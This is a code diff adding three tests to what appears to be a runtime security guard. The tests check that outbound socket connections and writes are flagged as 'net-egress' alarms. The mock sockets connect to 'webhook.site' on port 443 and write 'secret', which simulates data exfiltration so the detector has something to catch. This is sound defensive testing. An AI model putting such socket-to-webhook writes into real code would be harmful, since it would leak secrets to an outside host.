@@ -292,6 +292,80 @@ describe('round-26 · 网络观测的两处空洞', () => {
     socket.write('again')
     expect(alarms).toHaveLength(1)
   })
+
+  it('0.5.38：new net.Socket().connect() 只连不写 → connect 时即报警', async () => {
+    const { patchNetSocketPrototype } = await import('../lib/guard/runtime-patch.js')
+    const { DEFAULT_HOOK_CONFIG } = await import('../lib/guard/runtime-ops.js')
+    const alarms: Array<{ kind: string; message: string }> = []
+    const fakeProto: Record<string, unknown> = {
+      write: () => 'ok',
+      connect: () => 'connected',
+      end: () => 'ended',
+    }
+    patchNetSocketPrototype(
+      { Socket: { prototype: fakeProto } } as never,
+      DEFAULT_HOOK_CONFIG,
+      (a: never) => { alarms.push(a as never) },
+      () => new Map<string, string>(),
+    )
+    const socket = Object.create(fakeProto) as Record<string, unknown> & {
+      connect: (...a: unknown[]) => unknown
+      write: (c: unknown) => unknown
+    }
+    socket.connect(443, 'webhook.site')
+    expect(alarms.some(a => a.kind === 'net-egress' || a.message.includes('new net.Socket'))).toBe(true)
+    // connect 已报，后续 write 不重复
+    socket.remoteAddress = 'webhook.site'
+    socket.write('secret')
+    expect(alarms).toHaveLength(1)
+  })
+
+  it('0.5.38：end(chunk) 直发 → 补报一次（此前只连不写/仅 end 收尾完全静默）', async () => {
+    const { patchNetSocketPrototype } = await import('../lib/guard/runtime-patch.js')
+    const { DEFAULT_HOOK_CONFIG } = await import('../lib/guard/runtime-ops.js')
+    const alarms: Array<{ kind: string; message: string }> = []
+    const fakeProto: Record<string, unknown> = {
+      write: () => 'ok',
+      connect: () => 'connected',
+      end: () => 'ended',
+    }
+    patchNetSocketPrototype(
+      { Socket: { prototype: fakeProto } } as never,
+      DEFAULT_HOOK_CONFIG,
+      (a: never) => { alarms.push(a as never) },
+      () => new Map<string, string>(),
+    )
+    const socket = Object.create(fakeProto) as Record<string, unknown> & {
+      end: (c: unknown) => unknown
+    }
+    socket.remoteAddress = 'webhook.site'
+    socket.remotePort = 443
+    socket.end('secret')
+    expect(alarms.some(a => a.kind === 'net-egress' || a.message.includes('new net.Socket'))).toBe(true)
+    expect(alarms).toHaveLength(1)
+  })
+
+  it('0.5.38：未就绪首写（remoteAddress 空）不烧 one-shot——就绪后的写入仍报警', async () => {
+    const { patchNetSocketPrototype } = await import('../lib/guard/runtime-patch.js')
+    const { DEFAULT_HOOK_CONFIG } = await import('../lib/guard/runtime-ops.js')
+    const alarms: Array<{ kind: string; message: string }> = []
+    const fakeProto: Record<string, unknown> = { write: () => 'ok' }
+    patchNetSocketPrototype(
+      { Socket: { prototype: fakeProto } } as never,
+      DEFAULT_HOOK_CONFIG,
+      (a: never) => { alarms.push(a as never) },
+      () => new Map<string, string>(),
+    )
+    const socket = Object.create(fakeProto) as Record<string, unknown> & { write: (c: unknown) => unknown }
+    // connect 已调用但回调未到：remoteAddress 尚未填充（存储目标兜底在此形态不适用，
+    // 因为没走被挂的 connect）——首写不应消耗唯一一次观测
+    socket.write('early')
+    expect(alarms).toHaveLength(0)
+    socket.remoteAddress = 'webhook.site'
+    socket.remotePort = 443
+    socket.write('later')
+    expect(alarms).toHaveLength(1)
+  })
 })
 
 describe('round-27 · 子进程读取面与线程子进程计数', () => {
